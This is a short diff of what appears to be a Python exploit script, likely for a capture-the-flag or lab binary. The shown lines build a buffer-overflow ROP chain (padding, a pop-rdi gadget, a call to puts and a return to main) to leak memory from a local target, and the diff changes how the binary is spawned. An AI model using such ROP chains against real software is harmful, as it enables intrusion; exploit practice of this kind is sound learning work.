@@ -28,7 +28,7 @@ def run() -> bool:
 
     payload = flat(b"A" * OFFSET, p64(pop_rdi), p64(msg), p64(puts_plt), p64(main))
     for attempt in range(1, 4):
-        io = spawn(BIN)
+        io = spawn(BIN, no_aslr=False)
         io.sendline(payload)
         io.shutdown("send")
         out = io.recvall(timeout=8)
